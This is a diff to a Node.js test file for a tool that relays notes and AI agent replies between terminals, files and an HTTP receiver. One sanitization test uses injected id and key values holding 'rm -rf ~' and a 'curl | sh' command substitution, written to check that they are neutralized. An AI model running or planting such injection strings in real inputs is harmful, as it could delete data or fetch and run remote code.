@@ -1,6 +1,7 @@
 import test from 'node:test'
 import assert from 'node:assert/strict'
 import fs from 'node:fs/promises'
+import http from 'node:http'
 import os from 'node:os'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
@@ -21,7 +22,9 @@ import {
 } from '../src/core/store.ts'
 import {
   extractTerminalMarkers,
+  extractTerminalRecords,
   parseJsonlNotes,
+  parseJsonlRecords,
   parseRawNoteObject,
   summarizeTerminalTail
 } from '../src/core/parser.ts'
@@ -42,8 +45,11 @@ import {
 } from '../src/ingestors/orca-cli-bridge.ts'
 import {
   appendReply,
+  applyAiReply,
+  cleanThreadText,
   formatReplyMessage,
   isValidEnvironmentName,
+  replyCommandHint,
   resolveReplyRoute,
   sanitizeReplyText
 } from '../src/core/reply.ts'
@@ -1110,30 +1116,42 @@ test('reply: sanitizes control characters, escape sequences, line breaks, and le
   assert.equal(sanitizeReplyText('😀'.repeat(2000)).ok, true)
 })
 
-test('reply: prefixes the message with a sanitized key and the note id', () => {
+const HINT = (arg) => ` (answer in the inbox: orca-inbox-reply ${arg} --body-stdin)`
+
+test('reply: prefixes the message with a sanitized key and the note id, and ends with how to answer', () => {
   assert.equal(
     formatReplyMessage({ id: 'note_abc', dedupeKey: 'db-migration' }, 'go ahead'),
-    '[AI Inbox reply key=db-migration id=note_abc] go ahead'
+    `[AI Inbox reply key=db-migration id=note_abc] go ahead${HINT('--id note_abc')}`
   )
   assert.equal(
     formatReplyMessage({ id: 'note_abc' }, 'ok'),
-    '[AI Inbox reply id=note_abc] ok'
+    `[AI Inbox reply id=note_abc] ok${HINT('--id note_abc')}`
   )
   assert.equal(
     formatReplyMessage({ id: 'note_abc', dedupeKey: `evil] key\n${ESC}[31m[x` }, 'ok'),
-    '[AI Inbox reply key=evil_key_x id=note_abc] ok'
+    `[AI Inbox reply key=evil_key_x id=note_abc] ok${HINT('--id note_abc')}`
   )
+  // The whole message is one line: a line break would press Enter before the hint arrives.
+  assert.doesNotMatch(formatReplyMessage({ id: 'note_abc' }, 'ok'), /[\r\n]/)
   // Shell syntax in a sender-controlled key or id must not reach a shell prompt intact.
   const hostile = formatReplyMessage(
     { id: 'n;rm -rf ~|x&y', dedupeKey: 'k$(curl${IFS}x|sh)`id`>out' },
     'ok'
   )
+  // Neither the id nor the key survives cleaning unchanged, so no command is offered that would
+  // address a different note (or carry shell syntax).
   assert.equal(hostile, '[AI Inbox reply key=k_curl_IFS_x_sh_id_out id=n_rm_-rf_x_y] ok')
   assert.doesNotMatch(hostile.slice(0, hostile.indexOf(']')), /[$`;|&<>(){}~]/)
   assert.equal(
     formatReplyMessage({ id: 'note_1', dedupeKey: 'repo/feat:db-migration@v2+日本語' }, 'ok'),
-    '[AI Inbox reply key=repo/feat:db-migration@v2+日本語 id=note_1] ok'
+    `[AI Inbox reply key=repo/feat:db-migration@v2+日本語 id=note_1] ok${HINT('--id note_1')}`
   )
+  // An id that cleaning would change falls back to a key that it would not.
+  assert.equal(
+    formatReplyMessage({ id: 'note 1', dedupeKey: 'deploy-approval' }, 'ok'),
+    `[AI Inbox reply key=deploy-approval id=note_1] ok${HINT('--key deploy-approval')}`
+  )
+  assert.equal(replyCommandHint({ id: 'note 1', dedupeKey: 'two words' }), null)
 })
 
 test('reply: resolves local, paired, and missing-terminal destinations from the note terminalId only', () => {
@@ -1256,7 +1274,7 @@ test('orca-cli-bridge: sends a reply to a paired terminal once and reports stale
 
 test('reply: records survive storage round-trip and peer merge with a newer read change', () => {
   const note = upsertNote([], { id: 'note_1', title: 'Question', terminalId: 'term_1' }, 20, 1000).notes[0]
-  const reply = { id: 'reply_1', at: 2000, text: 'yes', terminalId: 'term_1', target: 'api · term_1 · local', by: 'desk-a' }
+  const reply = { id: 'reply_1', from: 'user', at: 2000, text: 'yes', terminalId: 'term_1', target: 'api · term_1 · local', by: 'desk-a' }
   const withReply = appendReply([note], 'note_1', reply, 2000)
 
   const restored = deserializeNotes(JSON.parse(JSON.stringify(withReply)))
@@ -1288,8 +1306,12 @@ test('reply: records survive storage round-trip and peer merge with a newer read
   const dirty = deserializeNotes([
     { ...note, replies: [{ ...reply, text: `ok${ESC}[31m\nnow`, by: `desk${String.fromCharCode(0x07)}` }] }
   ])
-  assert.equal(dirty[0].replies[0].text, 'ok now')
+  assert.equal(dirty[0].replies[0].text, 'ok\nnow')
   assert.equal(dirty[0].replies[0].by, 'desk')
+
+  // Records saved before threads existed have no `from`; they were all typed by the user.
+  const { from: _from, ...legacy } = reply
+  assert.equal(deserializeNotes([{ ...note, replies: [legacy] }])[0].replies[0].from, 'user')
 })
 
 test('reply: accepts paired environment names that are safe as one CLI argument', () => {
@@ -1614,5 +1636,298 @@ test('sender read: SSH-pulled and terminal-marker lines are replays too, through
     notes = poll(notes, 1200)
     assert.equal(notes[0].read, false, `${name}: Mark unread must survive a re-poll`)
     assert.equal(notes[0].lastSentAt, 200, name)
+  }
+})
+
+test('thread: AI reply text keeps Markdown line breaks and tabs but loses escapes and control characters', () => {
+  const fenced = 'Done:\r\n```sh\n\tpnpm test\n```\n'
+  assert.equal(cleanThreadText(fenced), 'Done:\n```sh\n\tpnpm test\n```')
+  assert.equal(
+    cleanThreadText(`ok${ESC}[31m red${ESC}[0m${String.fromCharCode(0x07)}${String.fromCharCode(0x202e)} next`),
+    'ok red\nnext'
+  )
+  assert.equal(cleanThreadText(`  \n ${ESC}[2J `), undefined)
+  assert.equal(cleanThreadText(42), undefined)
+  const long = cleanThreadText('😀'.repeat(4001))
+  assert.equal([...long].length, 4000)
+  assert.ok(long.endsWith('…'))
+})
+
+const threadNote = (extra = {}) =>
+  upsertNote([], { id: 'note_1', dedupeKey: 'deploy', title: 'Deploy?', body: 'Body', level: 'warn', terminalId: 'term_1', ...extra }, 20, 1000).notes
+
+test('thread: an AI reply is appended, marks the note unread and unarchived, and leaves level, title and body alone', () => {
+  const read = setNoteField(threadNote(), 'note_1', { read: true, archived: true }, 1100)
+  const applied = applyAiReply(read, { id: 'reply_a', noteId: 'note_1', text: 'Deployed.\n```\nok\n```', at: 1500, by: 'claude' }, 2000)
+  assert.deepEqual(applied.result, { outcome: 'added', noteId: 'note_1', replyId: 'reply_a' })
+  const note = applied.notes[0]
+  assert.equal(note.read, false)
+  assert.equal(note.archived, false)
+  assert.equal(note.updatedAt, 2000)
+  assert.deepEqual([note.level, note.title, note.body], ['warn', 'Deploy?', 'Body'])
+  assert.deepEqual(note.replies, [{ id: 'reply_a', from: 'ai', at: 1500, text: 'Deployed.\n```\nok\n```', by: 'claude' }])
+  assert.equal(applied.added.reply.id, 'reply_a')
+  assert.equal(computeCounts(applied.notes).unreadCount, 1)
+
+  // By dedupe key, and by key when the given id is unknown.
+  assert.equal(applyAiReply(read, { noteKey: 'deploy', text: 'via key' }, 2000).result.outcome, 'added')
+  assert.equal(applyAiReply(read, { noteId: 'note_x', noteKey: 'deploy', text: 'fallback' }, 2000).result.noteId, 'note_1')
+
+  assert.deepEqual(applyAiReply(read, { noteId: 'note_x', text: 'hi' }, 2000).result, { outcome: 'not_found' })
+  assert.equal(applyAiReply(read, { noteKey: 'other', text: 'hi' }, 2000).result.outcome, 'not_found')
+  assert.equal(applyAiReply(read, { noteId: 'note_1', text: `  ${ESC}[2J ` }, 2000).result.outcome, 'invalid')
+  assert.equal(applyAiReply(read, { text: 'no target' }, 2000).result.outcome, 'invalid')
+})
+
+test('thread: a reply id the thread already holds is a strict no-op, so it never undoes Mark read', () => {
+  let notes = applyAiReply(threadNote(), { id: 'reply_a', noteId: 'note_1', text: 'Done', at: 1500 }, 2000).notes
+  notes = setNoteField(notes, 'note_1', { read: true }, 2100)
+  const again = applyAiReply(notes, { id: 'reply_a', noteId: 'note_1', text: 'Done', at: 1500 }, 3000)
+  assert.equal(again.result.outcome, 'duplicate')
+  assert.equal(again.added, undefined)
+  assert.deepEqual(again.notes, notes)
+  assert.equal(again.notes[0].read, true)
+  assert.equal(again.notes[0].updatedAt, 2100)
+
+  // A full thread drops its oldest entries; one of those read again is not new either.
+  let full = threadNote()
+  for (let i = 0; i < 101; i += 1) {
+    full = applyAiReply(full, { id: `r${String(i).padStart(3, '0')}`, noteId: 'note_1', text: `n${i}`, at: 10_000 + i }, 20_000).notes
+  }
+  assert.equal(full[0].replies.length, 100)
+  assert.equal(full[0].replies[0].id, 'r001')
+  full = setNoteField(full, 'note_1', { read: true }, 30_000)
+  const trimmed = applyAiReply(full, { id: 'r000', noteId: 'note_1', text: 'n0', at: 10_000 }, 40_000)
+  assert.equal(trimmed.result.outcome, 'duplicate')
+  assert.equal(trimmed.notes[0].read, true)
+})
+
+test('thread: reply lines are parsed from JSONL and markers, never as notes, and hand-written lines get a stable id', () => {
+  const lines = [
+    JSON.stringify({ key: 'deploy', title: 'Deploy?', createdAt: 100 }),
+    JSON.stringify({ type: 'reply', id: 'reply_a', noteId: 'note_1', text: 'line1\nline2', at: 200, agent: 'claude' }),
+    JSON.stringify({ type: 'reply', key: 'deploy', body: 'hand written', createdAt: 300 }),
+    JSON.stringify({ type: 'reply', text: 'no target' })
+  ].join('\n')
+  const records = parseJsonlRecords(lines, 'file', {}, 'file:local')
+  assert.deepEqual(records.notes.map((n) => n.title), ['Deploy?'])
+  assert.deepEqual(records.replies[0], { id: 'reply_a', noteId: 'note_1', noteKey: undefined, text: 'line1\nline2', at: 200, by: 'claude' })
+  assert.equal(records.replies[1].noteKey, 'deploy')
+  assert.equal(records.replies[1].text, 'hand written')
+  assert.equal(records.replies.length, 2)
+  assert.deepEqual(parseJsonlNotes(lines, 'file').map((n) => n.title), ['Deploy?'])
+  assert.equal(parseRawNoteObject({ type: 'reply', key: 'deploy', text: 'x' }, { source: 'http' }), null)
+
+  const markers = extractTerminalRecords([
+    `[[ORCA_NOTE:${JSON.stringify({ type: 'reply', noteId: 'note_1', text: 'a ]] b' }).replace(/\]/g, '\\u005d')}]] trailing`
+  ])
+  assert.equal(markers.notes.length, 0)
+  assert.equal(markers.replies[0].text, 'a ]] b')
+  assert.equal(extractTerminalMarkers([`[[ORCA_NOTE:${JSON.stringify({ type: 'reply', noteId: 'n', text: 't' })}]]`]).length, 0)
+
+  const handWritten = records.replies[1]
+  const first = applyAiReply(threadNote(), handWritten, 1000)
+  const second = applyAiReply(first.notes, { ...handWritten }, 2000)
+  assert.equal(first.result.outcome, 'added')
+  assert.equal(second.result.outcome, 'duplicate')
+  assert.equal(second.notes[0].replies.length, 1)
+})
+
+test('thread: replayed note lines, re-polled reply lines and peer sync keep every reply exactly once', async () => {
+  const pollLines = [
+    { key: 'deploy', title: 'Deploy?', level: 'warn', createdAt: 100 },
+    { type: 'reply', id: 'reply_ai', key: 'deploy', text: 'Deployed', at: 300 }
+  ]
+  const sources = {
+    file: (ls) => parseJsonlRecords(ls.map((l) => JSON.stringify(l)).join('\n'), 'file', {}, 'file:local'),
+    ssh: async (ls) => {
+      const pulled = await pullSshTargets([{ host: 'dev-box', remotePath: '~/.orca/ai-inbox.jsonl' }], async () =>
+        ls.map((l) => JSON.stringify(l)).join('\n')
+      )
+      return pulled
+    },
+    marker: (ls) => extractTerminalRecords(ls.map((l) => `[[ORCA_NOTE:${JSON.stringify(l)}]]`))
+  }
+  for (const [name, parse] of Object.entries(sources)) {
+    const poll = async (notes, now) => {
+      const records = await parse(pollLines)
+      let next = records.notes.reduce((acc, input) => upsertNote(acc, input, 20, now).notes, notes)
+      for (const r of records.replies) next = applyAiReply(next, r, now).notes
+      return next
+    }
+    let notes = await poll([], 1000)
+    const id = notes[0].id
+    notes = appendReply(notes, id, { id: 'reply_user', from: 'user', at: 200, text: 'go?', terminalId: 'term_1' }, 1100)
+    notes = setNoteField(notes, id, { read: true }, 1200)
+    notes = await poll(notes, 1300)
+    notes = await poll(notes, 1400)
+    assert.deepEqual(notes[0].replies.map((r) => r.id), ['reply_user', 'reply_ai'], name)
+    assert.equal(notes[0].read, true, `${name}: a re-polled reply must not undo Mark read`)
+
+    // A newer send of the note itself (text changed) does not drop the thread.
+    const resent = upsertNote(notes, parseRawNoteObject({ key: 'deploy', title: 'Deploy now?', createdAt: 500 }, { source: name === 'marker' ? 'marker' : name }), 20, 1500).notes
+    assert.equal(resent[0].title, 'Deploy now?')
+    assert.deepEqual(resent[0].replies.map((r) => r.id), ['reply_user', 'reply_ai'], name)
+  }
+
+  // Notes re-sent over HTTP or re-captured from an agent event (never replayed, always applied) keep it too.
+  for (const source of ['http', 'agent-event']) {
+    let notes = upsertNote([], { dedupeKey: 'deploy', title: 'Deploy?', level: 'warn', source }, 20, 1000).notes
+    notes = appendReply(notes, notes[0].id, { id: 'reply_user', from: 'user', at: 200, text: 'go?' }, 1100)
+    notes = applyAiReply(notes, { id: 'reply_ai', noteKey: 'deploy', text: 'Deployed', at: 300 }, 1200).notes
+    const input = source === 'http'
+      ? parseRawNoteObject({ key: 'deploy', title: 'Deploy again?', level: 'blocker' }, { source: 'http' })
+      : { dedupeKey: 'deploy', title: 'Deploy again?', level: 'blocker', source }
+    const resent = upsertNote(notes, input, 20, 1300).notes
+    assert.equal(resent[0].title, 'Deploy again?', source)
+    assert.deepEqual(resent[0].replies.map((r) => r.id), ['reply_user', 'reply_ai'], source)
+  }
+
+  // Each peer has a reply the other has not seen; both end with both, once.
+  const base = threadNote()
+  const a = applyAiReply(base, { id: 'reply_a', noteId: 'note_1', text: 'from A', at: 1500 }, 2000).notes
+  const b = applyAiReply(base, { id: 'reply_b', noteId: 'note_1', text: 'from B', at: 1600 }, 2100).notes
+  const atA = mergePeerState({ notes: a, deleted: {} }, { notes: b, deleted: {} }, 20, 3000)
+  const atB = mergePeerState({ notes: b, deleted: {} }, { notes: atA.notes, deleted: {} }, 20, 3000)
+  assert.deepEqual(atA.notes[0].replies.map((r) => r.id), ['reply_a', 'reply_b'])
+  assert.deepEqual(atB.notes[0].replies.map((r) => r.id), ['reply_a', 'reply_b'])
+  assert.equal(atB.notes[0].replies[0].from, 'ai')
+  const settled = mergePeerState({ notes: atB.notes, deleted: {} }, { notes: atA.notes, deleted: {} }, 20, 3100)
+  assert.equal(settled.notes[0].replies.length, 2)
+
+  // The side that learns of an agent answer through sync is told about it, once, and only while unread.
+  assert.deepEqual(atA.addedReplies.map((x) => x.reply.id), ['reply_b'])
+  assert.deepEqual(atB.addedReplies.map((x) => x.reply.id), ['reply_a'])
+  assert.deepEqual(settled.addedReplies, [])
+  const readThere = setNoteField(b, 'note_1', { read: true }, 2500)
+  assert.deepEqual(mergePeerState({ notes: a, deleted: {} }, { notes: readThere, deleted: {} }, 20, 3000).addedReplies, [])
+  const userOnly = appendReply(base, 'note_1', { id: 'reply_u', from: 'user', at: 1700, text: 'hi' }, 2200)
+  assert.deepEqual(mergePeerState({ notes: base, deleted: {} }, { notes: userOnly, deleted: {} }, 20, 3000).addedReplies, [])
+  // A note new to this side notifies as a note, not once more per reply.
+  assert.deepEqual(mergePeerState({ notes: [], deleted: {} }, { notes: a, deleted: {} }, 20, 3000).addedReplies, [])
+})
+
+test('http-server: POST /replies needs auth, answers 404 for an unknown note, 201 when added and 200 when already there', async () => {
+  const seen = []
+  const receiver = await startHttpReceiver({
+    host: '127.0.0.1',
+    port: 0,
+    token: 'super-secret',
+    onNotes: async () => ({ added: 0, updated: 0, deduplicated: 0, suppressed: 0, results: [] }),
+    onReply: async (reply) => {
+      seen.push(reply)
+      if (reply.noteId === 'missing') return { outcome: 'not_found' }
+      return { outcome: seen.length === 1 ? 'added' : 'duplicate', noteId: reply.noteId, replyId: reply.id }
+    }
+  })
+  try {
+    const url = receiver.url.replace(/\/notes$/, '/replies')
+    const post = (body, token = 'super-secret') =>
+      fetch(url, {
+        method: 'POST',
+        headers: { 'content-type': 'application/json', ...(token ? { authorization: `Bearer ${token}` } : {}) },
+        body: typeof body === 'string' ? body : JSON.stringify(body)
+      })
+
+    assert.equal((await post({ noteId: 'note_1', text: 'hi' }, '')).status, 401)
+    assert.equal((await post({ noteId: 'note_1', text: 'hi' }, 'wrong')).status, 401)
+    assert.equal(seen.length, 0)
+
+    const added = await post({ id: 'reply_1', noteId: 'note_1', text: 'line1\nline2', at: 5 })
+    assert.equal(added.status, 201)
+    assert.deepEqual(await added.json(), { ok: true, outcome: 'added', noteId: 'note_1', replyId: 'reply_1' })
+    assert.equal(seen[0].text, 'line1\nline2')
+
+    assert.equal((await post({ id: 'reply_1', noteId: 'note_1', text: 'line1\nline2', at: 5 })).status, 200)
+
+    const missing = await post({ noteId: 'missing', text: 'hi' })
+    assert.equal(missing.status, 404)
+    assert.equal((await missing.json()).error, 'note_not_found')
+
+    assert.equal((await post({ text: 'no target' })).status, 400)
+    assert.equal((await post('{nope')).status, 400)
+    assert.equal((await post([{ noteId: 'note_1', text: 'x' }])).status, 400)
+  } finally {
+    await receiver.close()
+  }
+})
+
+test('orca-inbox-reply: writes a reply line, emits a marker that survives "]]", and treats 404 as final', async () => {
+  const cliPath = fileURLToPath(new URL('../bin/orca-inbox-reply', import.meta.url))
+  const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), 'ai-inbox-reply-cli-'))
+  const file = path.join(tmpDir, 'inbox.jsonl')
+  const env = { ...process.env, ORCA_INBOX_URL: '', ORCA_INBOX_TOKEN: '', ORCA_AGENT_NAME: 'claude' }
+  const run = (args, extra = {}) => execFileAsync(process.execPath, [cliPath, '--file', file, ...args], { timeout: 8000, env, ...extra })
+  try {
+    await run(['--id', 'note_1', '--body', 'Done.\n```\nok\n```'])
+    const child = execFile(process.execPath, [cliPath, '--file', file, '--key', 'deploy', '--body-stdin'], { env })
+    child.stdin.end('from stdin\n')
+    await new Promise((resolve, reject) => child.on('exit', (code) => (code === 0 ? resolve() : reject(new Error(`exit ${code}`)))))
+
+    const records = parseJsonlRecords(await fs.readFile(file, 'utf8'), 'file', {}, 'file:local')
+    assert.equal(records.notes.length, 0)
+    assert.equal(records.replies.length, 2)
+    assert.equal(records.replies[0].noteId, 'note_1')
+    assert.equal(records.replies[0].text, 'Done.\n```\nok\n```')
+    assert.equal(records.replies[0].by, 'claude')
+    assert.match(records.replies[0].id, /^reply_/)
+    assert.equal(typeof records.replies[0].at, 'number')
+    assert.equal(records.replies[1].noteKey, 'deploy')
+    assert.equal(records.replies[1].text, 'from stdin')
+    assert.notEqual(records.replies[0].id, records.replies[1].id)
+
+    const { stdout } = await run(['--marker', '--id', 'note_1', '--body', 'see [[link]] here'])
+    const marker = extractTerminalRecords(stdout.split('\n'))
+    assert.equal(marker.replies[0].text, 'see [[link]] here')
+
+    await assert.rejects(run(['--body', 'x']), /--id or --key/)
+    await assert.rejects(run(['--id', 'note_1']), /--body or --body-stdin/)
+    await assert.rejects(run(['--id', 'note_1', '--body', '   ']), /empty/)
+
+    // A receiver that knows no such note: exit 1 and queue nothing.
+    const before = await fs.readFile(file, 'utf8')
+    const receiver = await startHttpReceiver({
+      host: '127.0.0.1',
+      port: 0,
+      token: 't0ken',
+      onNotes: async () => ({ added: 0, updated: 0, deduplicated: 0, suppressed: 0, results: [] }),
+      onReply: async (reply) => (reply.noteId === 'note_1' ? { outcome: 'added', noteId: 'note_1', replyId: reply.id } : { outcome: 'not_found' })
+    })
+    try {
+      await assert.rejects(run(['--url', receiver.url, '--token', 't0ken', '--id', 'gone', '--body', 'x']), /404/)
+      await assert.rejects(run(['--url', receiver.url, '--token', 'bad', '--id', 'note_1', '--body', 'x']), /401/)
+      const ok = await run(['--url', receiver.url, '--token', 't0ken', '--id', 'note_1', '--body', 'x', '--json'])
+      const receipt = JSON.parse(ok.stdout)
+      assert.equal(receipt.transports[0].url, receiver.url.replace(/\/notes$/, '/replies'))
+      assert.equal(receipt.transports[0].response.outcome, 'added')
+      assert.equal(await fs.readFile(file, 'utf8'), before)
+    } finally {
+      await receiver.close()
+    }
+
+    // Orca unreachable: the reply is queued in the file, as orca-inbox-send does.
+    const probe = await startHttpReceiver({ host: '127.0.0.1', port: 0, onNotes: async () => ({}) })
+    const deadUrl = probe.url
+    await probe.close()
+    await run(['--url', deadUrl, '--id', 'note_1', '--body', 'queued'])
+    const after = parseJsonlRecords(await fs.readFile(file, 'utf8'), 'file', {}, 'file:local')
+    assert.equal(after.replies.at(-1).text, 'queued')
+    await assert.rejects(run(['--url', deadUrl, '--no-fallback', '--id', 'note_1', '--body', 'x']), /HTTP delivery failed/)
+
+    // A receiver without /replies (an older plugin) answers a plain 404: that is not "no such note".
+    const old = http.createServer((req, res) => {
+      res.writeHead(404, { 'content-type': 'application/json' })
+      res.end(JSON.stringify({ ok: false, error: 'not_found' }))
+    })
+    await new Promise((resolve) => old.listen(0, '127.0.0.1', resolve))
+    try {
+      await run(['--url', `http://127.0.0.1:${old.address().port}/notes`, '--id', 'note_1', '--body', 'to an old plugin'])
+      const queued = parseJsonlRecords(await fs.readFile(file, 'utf8'), 'file', {}, 'file:local')
+      assert.equal(queued.replies.at(-1).text, 'to an old plugin')
+    } finally {
+      await new Promise((resolve) => old.close(resolve))
+    }
+  } finally {
+    await fs.rm(tmpDir, { recursive: true, force: true })
   }
 })
